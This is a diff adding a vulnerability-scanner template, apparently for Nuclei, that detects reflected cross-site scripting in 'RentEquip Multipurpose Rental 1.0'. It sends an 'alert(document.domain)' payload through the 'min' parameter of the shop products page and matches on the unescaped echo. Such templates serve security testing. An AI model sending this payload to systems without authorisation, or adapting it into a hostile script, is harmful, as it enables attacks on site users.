@@ -1,0 +1,20 @@
+id: rentequip-xss
+info:
+  name: RentEquip Multipurpose Rental 1.0 - Cross Site Scripting
+  severity: medium
+  tags:
+  - xss
+  - unauth
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/shop/products?category=cordless-tools&min=1026553%3balert(document.domain)%2f%2f772'
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - status_code == 200
+    - contains(body, "rentequip") && contains(body, "1026553;alert(document.domain)//772")
+    - contains(content_type, "text/html")
+    condition: and
